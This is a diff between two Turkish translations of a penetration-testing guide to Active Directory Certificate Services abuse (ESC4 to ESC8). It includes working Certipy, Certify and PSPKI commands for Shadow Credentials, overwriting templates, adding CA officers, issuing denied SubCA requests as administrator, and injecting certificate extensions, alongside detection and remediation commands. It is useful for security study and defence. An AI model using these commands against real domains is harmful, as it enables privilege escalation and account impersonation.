+ESC4, bir kullanıcının sertifika şablonu üzerinde yazma ayrıcalıklarına sahip olması durumudur. Örneğin bu durum, ESC1'e karşı savunmasız hâle getirmek için sertifika şablonunun yapılandırmasının üzerine yazılarak istismar edilebilir.
 
-Kayıt olan kişinin konu bilgisini belirtmesine izin veren, ancak yalnızca Server Authentication kullanımına sahip bir şablon, tek başına kullanıcı oturum açma şablonu değildir. Şablon üzerinde etkili denetim haklarına sahip bir saldırgan, sertifika istemeden önce kimlik doğrulama EKU'larını veya uygulama politikalarını değiştirebilir; [Microsoft, Smartcard Logon EKU'sunun oturum açma amacını belgeliyor](https://learn.microsoft.com/en-us/windows-server/identity/ad-cs/certificate-template-concepts). CA'nin değiştirilmiş şablonu yayımladığını, istekte bulunanın kayıt olabildiğini, onay/imza gereksinimlerinin karşılandığını ve verilen sertifikanın hedeflenen hesaba eşlendiğini doğrulayın. Özellikle, [Full Enforcement modundaki yamalı etki alanı denetleyicileri](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers) güçlü eşleme olmadan sertifikaları reddeder; isteğe hedef UPN'yi eklemek bu gereksinimi aşmaz.
+İstekte bulunanın konuyu belirtmesine zaten izin veren ancak yalnızca Sunucu Kimlik Doğrulaması kullanımına sahip bir şablon, tek başına kullanıcı oturum açma şablonu değildir. Şablon üzerinde etkili denetim haklarına sahip bir saldırgan, sertifika istemeden önce kimlik doğrulama EKU'larını veya uygulama ilkelerini değiştirebilir; [Microsoft, Akıllı Kartla Oturum Açma EKU'sunun oturum açma amacını belgeliyor](https://learn.microsoft.com/en-us/windows-server/identity/ad-cs/certificate-template-concepts). Bir CA'nın değiştirilmiş şablonu yayımladığını, istekte bulunanın kayıt yapabildiğini, onay/imza gereksinimlerinin karşılandığını ve verilen sertifikanın hedeflenen hesapla eşleştiğini doğrulayın. Özellikle [Tam Zorlama modundaki yamalı etki alanı denetleyicileri](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers), güçlü eşleştirme olmadan sertifikaları reddeder; İsteğe hedef UPN'yi eklemek bu gereksinimi atlatmaz.
 
-Yukarıdaki yolda görebileceğimiz gibi, bu ayrıcalıklara yalnızca `JOHNPC` sahip; ancak kullanıcımız `JOHN`, `JOHNPC`'ye yönelik yeni `AddKeyCredentialLink` kenarına sahip. Bu teknik sertifikalarla ilgili olduğundan, bu saldırıyı da uyguladım. Saldırı [Shadow Credentials](https://posts.specterops.io/shadow-credentials-abusing-key-trust-account-mapping-for-takeover-8ee1a53566ab) olarak bilinir.<sup>[[8]](#references)</sup> İşte kurbanın NT hash'ini almak için Certipy'nin `shadow auto` komutuna kısa bir ön bakış.
+Yukarıdaki yolda görebildiğimiz üzere, bu ayrıcalıklara yalnızca `JOHNPC` sahip; ancak kullanıcımız `JOHN`, `JOHNPC` için yeni `AddKeyCredentialLink` kenarına sahip. Bu teknik sertifikalarla ilgili olduğundan, bu saldırıyı ben de uyguladım; bu saldırı [Gölge Kimlik Bilgileri](https://posts.specterops.io/shadow-credentials-abusing-key-trust-account-mapping-for-takeover-8ee1a53566ab) olarak bilinir.<sup>[[8]](#references)</sup> İşte kurbanın NT karmasını almak için Certipy'nin `shadow auto` komutuna kısa bir bakış.
 
 ```bash
 certipy shadow auto 'corp.local/john:Passw0rd!@dc.corp.local' -account 'johnpc'
 ```
 
-**Certipy**, tek bir komutla sertifika şablonunun yapılandırmasını değiştirebilir. **Varsayılan olarak** Certipy, yapılandırmayı **ESC1'e karşı savunmasız** hâle getirecek şekilde **değiştirir**. Ayrıca, eski yapılandırmayı kaydetmek için **`-save-old` parametresini belirtebiliriz**; bu, saldırımızdan sonra yapılandırmayı **geri yüklemek** için kullanışlı olacaktır.
+**Certipy** , tek bir komutla sertifika şablonunun yapılandırmasının üzerine yazabilir. **Varsayılan olarak**, Certipy yapılandırmanın **üzerine yazar** ve onu **ESC1'e karşı savunmasız** hâle getirir. Yapılandırmayı daha sonra saldırımızın ardından **geri yüklemek** için kullanışlı olacak eski yapılandırmayı kaydetmek üzere **`-save-old` parametresini de belirtebiliriz**.
 
 ```bash
 # Make template vuln to ESC1
@@ -223,27 +223,27 @@ certipy req -username john@corp.local -password Passw0rd -ca corp-DC-CA -target 
 certipy template -username john@corp.local -password Passw0rd -template ESC4-Test -configuration ESC4-Test.json
 ```
 
-## Savunmasız PKI Nesnesi Erişim Denetimi - ESC5
+## <span class="translation-source-anchor" id="vulnerable-pki-object-access-control---esc5"></span>Savunmasız PKI Nesnesi Erişim Denetimi - ESC5
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-4"></span>Açıklama
 
-Sertifika şablonlarının ve sertifika yetkilisinin ötesindeki çeşitli nesneleri de içeren, ACL tabanlı ilişkilerden oluşan geniş ağ, tüm AD CS sisteminin güvenliğini etkileyebilir. Güvenliği önemli ölçüde etkileyebilecek bu nesneler şunlardır:
+Sertifika şablonları ve sertifika yetkilisinin ötesinde çeşitli nesneleri içeren, ACL tabanlı ilişkilerden oluşan kapsamlı ağ, AD CS sisteminin tamamının güvenliğini etkileyebilir. Güvenliği önemli ölçüde etkileyebilen bu nesneler şunları içerir:
 
-- S4U2Self veya S4U2Proxy gibi yöntemlerle ele geçirilebilecek CA sunucusunun AD bilgisayar nesnesi.
+- S4U2Self veya S4U2Proxy gibi mekanizmalar aracılığıyla ele geçirilebilecek CA sunucusunun AD bilgisayar nesnesi.
 - CA sunucusunun RPC/DCOM sunucusu.
-- `CN=Public Key Services,CN=Services,CN=Configuration,DC=<DOMAIN>,DC=<COM>` kapsayıcı yolundaki tüm alt AD nesneleri veya kapsayıcıları. Bu yol, Sertifika Şablonları kapsayıcısı, Sertifika Yetkilileri kapsayıcısı, NTAuthCertificates nesnesi ve Enrollment Services kapsayıcısı gibi kapsayıcı ve nesneleri içerir ancak bunlarla sınırlı değildir.
+- Belirli kapsayıcı yolundaki `CN=Public Key Services,CN=Services,CN=Configuration,DC=<DOMAIN>,DC=<COM>` tüm alt AD nesneleri veya kapsayıcıları. Bu yol, Sertifika Şablonları kapsayıcısı, Sertifika Yetkilileri kapsayıcısı, NTAuthCertificates nesnesi ve Kayıt Hizmetleri Kapsayıcısı gibi kapsayıcı ve nesneleri içerir ancak bunlarla sınırlı değildir.
 
-Düşük ayrıcalıklı bir saldırgan bu kritik bileşenlerden herhangi birinin denetimini ele geçirmeyi başarırsa PKI sisteminin güvenliği tehlikeye girebilir.<sup>[[6]](#references)</sup>
+Düşük ayrıcalıklı bir saldırgan bu kritik bileşenlerden herhangi birinin kontrolünü ele geçirmeyi başarırsa PKI sisteminin güvenliği tehlikeye girebilir.<sup>[[6]](#references)</sup>
 
 ## EDITF_ATTRIBUTESUBJECTALTNAME2 - ESC6
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-5"></span>Açıklama
 
-[**CQure Academy gönderisinde**](https://cqureacademy.com/blog/enhanced-key-usage) ele alınan konu, Microsoft'un açıkladığı üzere **`EDITF_ATTRIBUTESUBJECTALTNAME2`** bayrağının etkilerine de değinir. Sertifika Yetkilisi (CA) üzerinde etkinleştirildiğinde bu yapılandırma, Active Directory®'den oluşturulanlar da dahil olmak üzere **herhangi bir isteğin** **subject alternative name** alanına **kullanıcı tanımlı değerlerin** eklenmesine izin verir. Sonuç olarak bu özellik, saldırganın etki alanı **kimlik doğrulaması** için yapılandırılmış **herhangi bir şablon** üzerinden sertifika almasına olanak tanır; buna standart User şablonu gibi, **ayrıcalıksız** kullanıcıların sertifika almasına açık şablonlar da dahildir. Böylece saldırgan, etki alanı yöneticisi veya etki alanındaki **diğer herhangi bir etkin varlık** olarak kimlik doğrulaması yapmasını sağlayacak bir sertifika edinebilir.<sup>[[9]](#references)</sup>
+[**CQure Academy gönderisinde**](https://cqureacademy.com/blog/enhanced-key-usage) ele alınan konu, Microsoft'un açıkladığı üzere **`EDITF_ATTRIBUTESUBJECTALTNAME2`** bayrağının etkilerine de değiniyor. Bir Sertifika Yetkilisi'nde (CA) etkinleştirildiğinde bu yapılandırma, Active Directory®'den oluşturulanlar da dahil olmak üzere **herhangi bir isteğin** **alternatif konu adına** **kullanıcı tanımlı değerlerin** eklenmesine izin verir. Bunun sonucunda **bir saldırgan** , etki alanı **kimlik doğrulaması** için yapılandırılmış **herhangi bir şablon** üzerinden (standart Kullanıcı şablonu gibi **ayrıcalıksız** kullanıcıların kayıt olmasına izin verenler de dahil) sertifika alabilir. Böylece saldırgan, etki alanı yöneticisi veya etki alanındaki **başka herhangi bir etkin kimlik** olarak kimlik doğrulaması yapmasını sağlayan bir sertifika edinebilir.<sup>[[9]](#references)</sup>
 
-**Not**: `certreq.exe` içindeki `-attrib "SAN:"` argümanı (“Name Value Pairs” olarak anılır) aracılığıyla Certificate Signing Request (CSR) içine **alternative names** ekleme yöntemi, ESC1'deki SAN exploitation stratejisinden **farklıdır**. Buradaki fark, **hesap bilgilerinin nasıl kapsüllendiğidir**—bir extension yerine sertifika attribute'u içinde.
+**Not**: Sertifika İmzalama İsteği'ne (CSR) **alternatif adlar** eklemek için `certreq.exe` içindeki `-attrib "SAN:"` bağımsız değişkenini kullanma yaklaşımı (“Ad Değer Çiftleri” olarak anılır), ESC1'deki SAN'ları istismar etme stratejisinden **farklıdır** . Buradaki fark, hesap bilgilerinin bir uzantı yerine sertifika özniteliği içinde **nasıl kapsüllendiğidir**.
 
-### Kötüye Kullanım
+### <span class="translation-source-anchor" id="abuse-3"></span>Kötüye Kullanım
 
 Ayarın etkin olup olmadığını doğrulamak için kuruluşlar `certutil.exe` ile aşağıdaki komutu kullanabilir:
 
@@ -251,13 +251,13 @@ Ayarın etkin olup olmadığını doğrulamak için kuruluşlar `certutil.exe` i
 certutil -config "CA_HOST\CA_NAME" -getreg "policy\EditFlags"
 ```
 
-Bu işlem esasen **uzak kayıt defteri erişimi** kullanır; bu nedenle alternatif bir yaklaşım şöyle olabilir:
+Bu işlem, esasen **uzak kayıt defterine erişim** kullanır; bu nedenle alternatif bir yöntem şöyle olabilir:
 
 ```bash
 reg.exe query \\<CA_SERVER>\HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\CertSvc\Configuration\<CA_NAME>\PolicyModules\CertificateAuthority_MicrosoftDefault.Policy\ /v EditFlags
 ```
 
-[**Certify**](https://github.com/GhostPack/Certify) ve [**Certipy**](https://github.com/ly4k/Certipy) gibi araçlar bu yanlış yapılandırmayı tespit edip exploit edebilir:<sup>[[4]](#references)</sup>
+[**Certify**](https://github.com/GhostPack/Certify) ve [**Certipy**](https://github.com/ly4k/Certipy) gibi araçlar bu yanlış yapılandırmayı tespit edip istismar edebilir:<sup>[[4]](#references)</sup>
 
 ```bash
 # Detect vulnerabilities, including this one
@@ -268,45 +268,45 @@ Certify.exe request /ca:dc.domain.local\theshire-DC-CA /template:User /altname:l
 certipy req -username john@corp.local -password Passw0rd -ca corp-DC-CA -target ca.corp.local -template User -upn administrator@corp.local
 ```
 
-Bu ayarları değiştirmek için, **domain yönetici** haklarına veya eşdeğerine sahip olunduğu varsayılarak, aşağıdaki komut herhangi bir iş istasyonundan çalıştırılabilir:
+Bu ayarları değiştirmek için, etki alanı **yönetici** haklarına veya eşdeğer yetkilere sahip olunduğu varsayımıyla, herhangi bir iş istasyonundan şu komut çalıştırılabilir:
 
 ```bash
 certutil -config "CA_HOST\CA_NAME" -setreg policy\EditFlags +EDITF_ATTRIBUTESUBJECTALTNAME2
 ```
 
-Bu yapılandırmayı ortamınızda devre dışı bırakmak için flag şu komutla kaldırılabilir:
+Ortamınızda bu yapılandırmayı devre dışı bırakmak için bayrak şu komutla kaldırılabilir:
 
 ```bash
 certutil -config "CA_HOST\CA_NAME" -setreg policy\EditFlags -EDITF_ATTRIBUTESUBJECTALTNAME2
 ```
 
 > [!WARNING]
-> Mayıs 2022 güvenlik güncellemelerinden sonra oluşturulan yeni **sertifikalar**, **istekte bulunanın `objectSid` özelliğini** içeren bir **güvenlik uzantısı** barındıracaktır. ESC1 için bu SID, belirtilen SAN'dan türetilir. Ancak **ESC6** için SID, SAN'ı değil, **istekte bulunanın `objectSid` değerini** yansıtır.\
-> ESC6'yı istismar etmek için sistemin, **SAN'a yeni güvenlik uzantısından daha yüksek öncelik veren** ESC10 (Zayıf Sertifika Eşlemeleri) açığına sahip olması gerekir.
+> Mayıs 2022 güvenlik güncelleştirmelerinin ardından yeni verilen **sertifikalar** , **istekte bulunanın `objectSid` özelliğini** içeren bir **güvenlik uzantısı** barındırır. ESC1'de bu SID, belirtilen SAN'dan türetilir. Ancak **ESC6** için SID, SAN'ı değil, **istekte bulunanın `objectSid` değerini** yansıtır.\
+> ESC6'dan yararlanmak için sistemin, **SAN'a yeni güvenlik uzantısından daha fazla öncelik veren** ESC10'a (Zayıf Sertifika Eşlemeleri) karşı savunmasız olması gerekir.
 
-## Zafiyetli Sertifika Yetkilisi Erişim Denetimi - ESC7
+## <span class="translation-source-anchor" id="vulnerable-certificate-authority-access-control---esc7"></span>Güvenlik Açığı Bulunan Sertifika Yetkilisi Erişim Denetimi - ESC7
 
-### Saldırı 1
+### <span class="translation-source-anchor" id="attack-1"></span>Saldırı 1
 
-#### Açıklama
+#### <span class="translation-source-anchor" id="explanation-6"></span>Açıklama
 
-Sertifika yetkilisi erişim denetimi, CA eylemlerini yöneten bir dizi izinle sağlanır. Bu izinler, `certsrv.msc`'ye erişerek, bir CA'ya sağ tıklayarak, özellikleri seçerek ve ardından Güvenlik sekmesine giderek görüntülenebilir. Ayrıca, izinler PSPKI modülüyle aşağıdaki gibi komutlar kullanılarak listelenebilir:
+Sertifika yetkilisinin erişim denetimi, CA eylemlerini düzenleyen bir dizi izin aracılığıyla sağlanır. Bu izinleri görüntülemek için `certsrv.msc`'yi açın, bir CA'ya sağ tıklayın, Özellikler'i seçin ve Güvenlik sekmesine gidin. Ayrıca izinler, aşağıdaki gibi komutlar kullanılarak PSPKI modülüyle listelenebilir:
 
 ```bash
 Get-CertificationAuthority -ComputerName dc.domain.local | Get-CertificationAuthorityAcl | select -expand Access
 ```
 
-Bu, sırasıyla “CA administrator” ve “Certificate Manager” rollerine karşılık gelen **`ManageCA`** ve **`ManageCertificates`** temel hakları hakkında bilgi sağlar.<sup>[[6]](#references)</sup>
+Bu, sırasıyla “CA yöneticisi” ve “Sertifika Yöneticisi” rollerine karşılık gelen temel izinler, yani **`ManageCA`** ve **`ManageCertificates`**, hakkında bilgi sağlar.<sup>[[6]](#references)</sup>
 
-#### Abuse
+#### <span class="translation-source-anchor" id="abuse-4"></span>Kötüye Kullanım
 
-Bir sertifika yetkilisi üzerinde **`ManageCA`** haklarına sahip olmak, principal’ın PSPKI kullanarak ayarları uzaktan değiştirmesine olanak tanır. Buna, herhangi bir template’te SAN belirtimine izin vermek için **`EDITF_ATTRIBUTESUBJECTALTNAME2`** flag’ini etkinleştirmek de dahildir; bu, domain yükseltmenin kritik bir unsurudur.
+Bir sertifika yetkilisinde **`ManageCA`** izinlerine sahip olmak, sorumlu öznenin PSPKI kullanarak ayarları uzaktan değiştirmesini sağlar. Buna, herhangi bir şablonda SAN belirtimine izin vermek için **`EDITF_ATTRIBUTESUBJECTALTNAME2`** bayrağını açıp kapatmak da dahildir; bu, etki alanı ayrıcalıklarını yükseltmenin kritik bir unsurudur.
 
-Bu süreci basitleştirmek için PSPKI’nin **Enable-PolicyModuleFlag** cmdlet’i kullanılabilir; böylece doğrudan GUI ile etkileşime gerek kalmadan değişiklik yapılabilir.
+Bu işlemi basitleştirmek için PSPKI’nin **Enable-PolicyModuleFlag** cmdlet’i kullanılabilir; böylece doğrudan grafik arayüzle etkileşime geçmeden değişiklik yapılabilir.
 
-**`ManageCertificates`** haklarına sahip olmak, bekleyen isteklerin onaylanmasını sağlar ve böylece “CA certificate manager approval” korumasını etkili biçimde aşar.
+**`ManageCertificates`** izinlerine sahip olmak, bekleyen isteklerin onaylanmasını ve böylece “CA sertifika yöneticisi onayı” korumasının aşılmasını sağlar.
 
-Bir sertifikayı istemek, onaylamak ve indirmek için **Certify** ve **PSPKI** modülleri birlikte kullanılabilir:
+Bir sertifika istemek, onaylamak ve indirmek için **Certify** ve **PSPKI** modülleri birlikte kullanılabilir:
 
 ```bash
 # Request a certificate that will require an approval
@@ -324,26 +324,26 @@ Get-CertificationAuthority -ComputerName dc.domain.local | Get-PendingRequest -R
 Certify.exe download /ca:dc.domain.local\theshire-DC-CA /id:336
 ```
 
-### Attack 2
+### <span class="translation-source-anchor" id="attack-2"></span>Saldırı 2
 
-#### Açıklama
+#### <span class="translation-source-anchor" id="explanation-7"></span>Açıklama
 
 > [!WARNING]
-> **Önceki saldırıda**, **ESC6 attack** gerçekleştirmek için **EDITF_ATTRIBUTESUBJECTALTNAME2** flag'ini **etkinleştirmek** üzere **`Manage CA`** permissions kullanılmıştı, ancak CA service (`CertSvc`) yeniden başlatılana kadar bunun hiçbir etkisi olmayacaktır. Bir kullanıcı `Manage CA` access right'ına sahip olduğunda, **service'i yeniden başlatmasına** da izin verilir. Ancak bu, kullanıcının service'i uzaktan yeniden başlatabileceği anlamına **gelmez**. Ayrıca, Mayıs 2022 güvenlik güncellemeleri nedeniyle **ESC6, yamalanmış ortamların çoğunda varsayılan olarak çalışmayabilir**.
+> **Önceki saldırıda** **`Manage CA`** izinleri, **ESC6 saldırısını** gerçekleştirmek için **EDITF_ATTRIBUTESUBJECTALTNAME2** bayrağını **etkinleştirmek** amacıyla kullanıldı, ancak CA hizmeti (`CertSvc`) yeniden başlatılana kadar bunun hiçbir etkisi olmaz. Bir kullanıcının `Manage CA` erişim hakkı olduğunda, **hizmeti yeniden başlatmasına** da izin verilir. Ancak bu, **kullanıcının hizmeti uzaktan yeniden başlatabileceği anlamına gelmez**. Ayrıca, Mayıs 2022 güvenlik güncelleştirmeleri nedeniyle, E**SC6 saldırısı çoğu güncelleme uygulanmış ortamda varsayılan olarak çalışmayabilir** .
 
 Bu nedenle burada başka bir saldırı sunulmaktadır.
 
-Ön koşullar:
+Perquisites:
 
-- Yalnızca **`ManageCA` permission**
-- **`Manage Certificates`** permission (**`ManageCA`** üzerinden verilebilir)
-- **`SubCA`** certificate template'i **etkinleştirilmiş** olmalıdır (**`ManageCA`** üzerinden etkinleştirilebilir)
+- Yalnızca **`ManageCA` izni**
+- **`Manage Certificates`** izni (**`ManageCA`** üzerinden verilebilir)
+- Sertifika şablonu **`SubCA`** **etkinleştirilmiş** olmalıdır (**`ManageCA`** üzerinden etkinleştirilebilir)
 
-Bu teknik, `Manage CA` _ve_ `Manage Certificates` access right'larına sahip kullanıcıların **başarısız certificate request'lerini onaylayabilmesine** dayanır. **`SubCA`** certificate template'i **ESC1'e karşı savunmasızdır**, ancak template'e yalnızca **administrators** enroll olabilir. Dolayısıyla bir **user**, **`SubCA`** template'ine enroll olmayı **talep edebilir**; bu talep **reddedilir**, ancak **daha sonra yönetici tarafından onaylanır**.<sup>[[6]](#references)</sup>
+Bu teknik, `Manage CA` _ve_ `Manage Certificates` erişim haklarına sahip kullanıcıların **başarısız sertifika isteklerini düzenleyebilmesine** dayanır. **`SubCA`** sertifika şablonu **ESC1’e karşı savunmasızdır**, ancak şablona yalnızca **yöneticiler** kaydolabilir. Dolayısıyla bir **kullanıcı** , **`SubCA`** şablonuna kaydolmak için **istekte** bulunabilir; istek **reddedilir** , ancak **daha sonra yönetici tarafından düzenlenir**.<sup>[[6]](#references)</sup>
 
-#### Kötüye Kullanım
+#### <span class="translation-source-anchor" id="abuse-5"></span>Kötüye Kullanım
 
-Kullanıcınızı yeni bir officer olarak ekleyerek kendinize **`Manage Certificates`** access right'ını verebilirsiniz.
+Kullanıcınızı yeni bir görevli olarak ekleyerek **`Manage Certificates` erişim hakkını kendinize verebilirsiniz** .
 
 ```bash
 certipy ca -ca 'corp-DC-CA' -add-officer john -username john@corp.local -password Passw0rd
@@ -352,7 +352,7 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Successfully added officer 'John' on 'corp-DC-CA'
 ```
 
-**`SubCA`** şablonu, `-enable-template` parametresiyle **CA üzerinde etkinleştirilebilir**. Varsayılan olarak `SubCA` şablonu etkindir.
+**`SubCA`** şablonu, `-enable-template` parametresiyle CA üzerinde **etkinleştirilebilir** . Varsayılan olarak `SubCA` şablonu etkindir.
 
 ```bash
 # List templates
@@ -366,9 +366,9 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Successfully enabled 'SubCA' on 'corp-DC-CA'
 ```
 
-Bu saldırı için ön koşulları yerine getirdiysek, **`SubCA` şablonunu temel alan bir sertifika talep ederek** başlayabiliriz.
+Bu saldırı için ön koşulları yerine getirdiysek, **`SubCA` şablonuna dayalı bir sertifika isteyerek** başlayabiliriz.
 
-**Bu istek reddedile**cektir, ancak özel anahtarı kaydedip istek kimliğini not edeceğiz.
+**Bu istek reddedilecek**, ancak özel anahtarı kaydedip istek kimliğini not edeceğiz.
 
 ```bash
 certipy req -username john@corp.local -password Passw0rd -ca corp-DC-CA -target ca.corp.local -template SubCA -upn administrator@corp.local
@@ -382,7 +382,7 @@ Would you like to save the private key? (y/N) y
 [-] Failed to request certificate
 ```
 
-**`Manage CA` ve `Manage Certificates`** yetkileriyle, `ca` komutunu ve `-issue-request <request ID>` parametresini kullanarak **başarısız sertifika isteğini düzenleyebiliriz**.
+**`Manage CA` ve `Manage Certificates`** haklarımızla, başarısız olan sertifika isteğini `ca` komutunu ve `-issue-request <request ID>` parametresini kullanarak **verebiliriz** .
 
 ```bash
 certipy ca -ca 'corp-DC-CA' -issue-request 785 -username john@corp.local -password Passw0rd
@@ -391,7 +391,7 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Successfully issued certificate
 ```
 
-Ve son olarak, `req` komutunu ve `-retrieve <request ID>` parametresini kullanarak **verilen sertifikayı alabiliriz**.
+Son olarak, verilen sertifikayı `req` komutunu ve `-retrieve <request ID>` parametresini kullanarak **alabiliriz** .
 
 ```bash
 certipy req -username john@corp.local -password Passw0rd -ca corp-DC-CA -target ca.corp.local -retrieve 785
@@ -405,77 +405,77 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Saved certificate and private key to 'administrator.pfx'
 ```
 
-### Attack 3 – Manage Certificates Extension Abuse (SetExtension)
+### <span class="translation-source-anchor" id="attack-3--manage-certificates-extension-abuse-setextension"></span>Saldırı 3 – Manage Certificates Uzantısının Kötüye Kullanımı (SetExtension)
 
-#### Açıklama
+#### <span class="translation-source-anchor" id="explanation-8"></span>Açıklama
 
-Klasik ESC7 kötüye kullanımlarına (EDITF attributes etkinleştirme veya bekleyen istekleri onaylama) ek olarak, **Certify 2.0**, Enterprise CA üzerinde yalnızca *Manage Certificates* (diğer adıyla **Certificate Manager / Officer**) rolünü gerektiren yepyeni bir primitive ortaya çıkardı.<sup>[[3]](#references)</sup>
+Klasik ESC7 kötüye kullanımlarına (EDITF özniteliklerini etkinleştirme veya bekleyen istekleri onaylama) ek olarak, **Certify 2.0** , Enterprise CA üzerinde yalnızca *Manage Certificates* (diğer adıyla **Certificate Manager / Officer**) rolünü gerektiren yepyeni bir saldırı olanağını ortaya çıkardı.<sup>[[3]](#references)</sup>
 
-`ICertAdmin::SetExtension` RPC yöntemi, *Manage Certificates* yetkisine sahip herhangi bir principal tarafından çalıştırılabilir. Bu yöntem geleneksel olarak meşru CA'lar tarafından **bekleyen** isteklerdeki uzantıları güncellemek için kullanılsa da saldırgan, onay bekleyen bir isteğe **varsayılan olmayan bir sertifika uzantısı** (örneğin `1.1.1.1` gibi özel bir *Certificate Issuance Policy* OID'si) **eklemek** için yöntemi kötüye kullanabilir.
+`ICertAdmin::SetExtension` RPC yöntemi, *Manage Certificates* yetkisine sahip herhangi bir sorumlu tarafından yürütülebilir.  Yöntem geleneksel olarak meşru CA'lar tarafından **bekleyen** isteklerin uzantılarını güncellemek için kullanılırken, bir saldırgan bu yöntemi kötüye kullanarak onay bekleyen bir isteğe ***varsayılan olmayan* bir sertifika uzantısı** (örneğin `1.1.1.1` gibi özel bir *Sertifika Verme İlkesi* OID'si) ekleyebilir.
 
-Hedeflenen template bu uzantı için **varsayılan bir değer tanımlamadığından**, istek sonunda düzenlendiğinde CA saldırganın kontrolündeki değerin üzerine yazmaz. Bu nedenle ortaya çıkan sertifika, saldırganın seçtiği bir uzantıyı içerir. Bu uzantı şunları sağlayabilir:
+Hedeflenen şablon bu uzantı için **varsayılan bir değer tanımlamadığından**, istek sonunda verildiğinde CA, saldırganın denetimindeki değerin üzerine yazmaz.  Dolayısıyla ortaya çıkan sertifika, saldırganın seçtiği ve şunları sağlayabilecek bir uzantı içerir:
 
-* Diğer savunmasız template'lerin Application / Issuance Policy gereksinimlerini karşılayarak ayrıcalık yükseltmeye yol açabilir.
-* Üçüncü taraf sistemlerde sertifikaya beklenmedik güven kazandıran ek EKU'lar veya policies enjekte edebilir.
+* Diğer savunmasız şablonların Uygulama / Verme İlkesi gereksinimlerini karşılayabilir (yetki yükseltmeye yol açar).
+* Sertifikaya üçüncü taraf sistemlerde beklenmedik güven sağlayan ek EKU'lar veya ilkeler ekleyebilir.
 
-Kısacası, daha önce ESC7'nin “daha az güçlü” kısmı olarak değerlendirilen *Manage Certificates*, artık CA yapılandırmasına dokunmadan veya daha kısıtlayıcı *Manage CA* yetkisini gerektirmeden tam ayrıcalık yükseltme ya da uzun vadeli kalıcılık için kullanılabilir.
+Kısacası, daha önce ESC7'nin “daha az güçlü” tarafı olarak görülen *Manage Certificates* , artık CA yapılandırmasına dokunmadan veya daha kısıtlayıcı *Manage CA* hakkını gerektirmeden tam yetki yükseltme ya da uzun süreli kalıcılık için kullanılabilir.
 
-#### Certify 2.0 ile primitive'in kötüye kullanılması
+#### <span class="translation-source-anchor" id="abusing-the-primitive-with-certify-20"></span>Certify 2.0 ile bu olanağın kötüye kullanılması
 
-1. **Beklemede kalacak bir sertifika isteği gönderin.** Bu, yönetici onayı gerektiren bir template kullanılarak sağlanabilir:
+1. ***Beklemede* kalacak bir sertifika isteği gönderin.**  Bu, yönetici onayı gerektiren bir şablonla sağlanabilir:
    ```powershell
    Certify.exe request --ca SERVER\\CA-NAME --template SecureUser --subject "CN=User" --manager-approval
    # Take note of the returned Request ID
    ```
 
-2. **Yeni `manage-ca` komutunu kullanarak bekleyen isteğe özel bir uzantı ekleyin**:
+2. Yeni `manage-ca` komutunu kullanarak **bekleyen isteğe özel bir uzantı ekleyin** :
    ```powershell
    Certify.exe manage-ca --ca SERVER\\CA-NAME \
                      --request-id 1337 \
                      --set-extension "1.1.1.1=DER,10,01 01 00 00"  # fake issuance-policy OID
    ```
-   *Şablon, *Certificate Issuance Policies* uzantısını zaten tanımlamıyorsa, yukarıdaki değer sertifika verildikten sonra korunur.*
+   *Şablon *Certificate Issuance Policies* uzantısını zaten tanımlamıyorsa, yukarıdaki değer sertifika verildikten sonra da korunur.*
 
-3. **İsteği gönderin** (rolünüzde *Manage Certificates* onay hakları da varsa) veya bir operatörün onaylamasını bekleyin. Sertifika verildikten sonra indirin:
+3. **İsteği verin** (rolünüzde ayrıca *Manage Certificates* onay hakları varsa) veya bir operatörün onaylamasını bekleyin.  Sertifika verildikten sonra indirin:
    ```powershell
    Certify.exe request-download --ca SERVER\\CA-NAME --id 1337
    ```
 
-4. Ortaya çıkan sertifika artık kötü amaçlı issuance-policy OID'sini içerir ve sonraki saldırılarda (ör. ESC13, domain yükseltme vb.) kullanılabilir.
+4. Ortaya çıkan sertifika artık kötü amaçlı verme ilkesi OID'sini içerir ve sonraki saldırılarda (ör. ESC13, etki alanında yetki yükseltme vb.) kullanılabilir.
 
-> NOT: Aynı saldırı, Certipy ≥ 4.7 ile `ca` komutu ve `-set-extension` parametresi kullanılarak da gerçekleştirilebilir.
+> NOT:  Aynı saldırı, `ca` komutu ve `-set-extension` parametresi aracılığıyla Certipy ≥ 4.7 ile de gerçekleştirilebilir.
 
-## NTLM Relay to AD CS HTTP Endpoints – ESC8
+## <span class="translation-source-anchor" id="ntlm-relay-to-ad-cs-http-endpoints--esc8"></span>AD CS HTTP Uç Noktalarına NTLM Aktarımı – ESC8
 
-### Açıklama
+### <span class="translation-source-anchor" id="explanation-9"></span>Açıklama
 
 > [!TIP]
-> **AD CS'nin kurulu olduğu** ortamlarda, **web enrollment endpoint'i varsa ve güvenlik açığına sahipse** ve **domain bilgisayarlarının kayıt olmasına ve client authentication'a izin veren en az bir certificate template yayımlanmışsa** (varsayılan **`Machine`** template'i gibi), spooler servisi etkin olan **herhangi bir bilgisayar saldırgan tarafından ele geçirilebilir**!
+>  **AD CS'nin kurulu** olduğu ortamlarda, **savunmasız bir web kaydı uç noktası** varsa ve **etki alanı bilgisayarlarının kayıt olmasına ve istemci kimlik doğrulamasına** izin veren en az bir **sertifika şablonu yayımlanmışsa** (varsayılan **`Machine`** şablonu gibi), yazdırma birimi hizmeti etkin olan **herhangi bir bilgisayarın bir saldırgan tarafından ele geçirilmesi mümkün hale gelir**!
 
-AD CS, yöneticilerin kurabileceği ek sunucu rolleri aracılığıyla kullanılabilen, HTTP tabanlı çeşitli enrollment yöntemlerini destekler. HTTP tabanlı sertifika enrollment arayüzleri **NTLM relay saldırılarına** açıktır. **Ele geçirilmiş bir makineden** saldırgan, gelen NTLM bağlantısıyla kimlik doğrulaması yapan herhangi bir AD hesabını taklit edebilir. Saldırgan, kurban hesabını taklit ederken bu web arayüzlerine erişerek `User` veya `Machine` certificate template'lerini kullanıp client authentication sertifikası **isteyebilir**.
